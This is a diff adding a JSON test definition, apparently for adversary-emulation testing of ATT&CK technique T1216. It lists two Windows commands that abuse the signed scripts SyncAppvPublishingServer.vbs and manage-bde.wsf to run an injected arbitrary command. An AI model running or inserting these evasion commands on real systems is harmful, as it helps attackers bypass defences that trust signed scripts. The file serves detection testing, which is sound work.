@@ -1,0 +1,19 @@
+{
+  "ID": "T1216",
+  "Title": "Signed Script Proxy Execution",
+  "Description": "This technique covers adversaries abusing legitimately signed scripts to proxy execution of arbitrary commands or code, evading defenses that trust signed scripts.",
+  "atomic_tests": [
+    {
+      "title": "SyncAppvPublishingServer Signed Script PowerShell Command Execution",
+      "auto_generated_guid": "275d963d-3f36-476c-8bef-a2a3960ee6eb",
+      "description": "Uses the signed SyncAppvPublishingServer.vbs script to proxy execution of an arbitrary PowerShell command, launching calc.exe.",
+      "command": "C:\\windows\\system32\\SyncAppvPublishingServer.vbs \"\\n;#{command_to_execute}\"\n"
+    },
+    {
+      "title": "manage-bde.wsf Signed Script Command Execution",
+      "auto_generated_guid": "2a8f2d3c-3dec-4262-99dd-150cb2a4d63a",
+      "description": "Sets the comspec environment variable to an arbitrary command and invokes the signed manage-bde.wsf script via cscript to proxy its execution.",
+      "command": "set comspec=#{command_to_execute}\ncscript %windir%\\System32\\manage-bde.wsf\n"
+    }
+  ]
+}
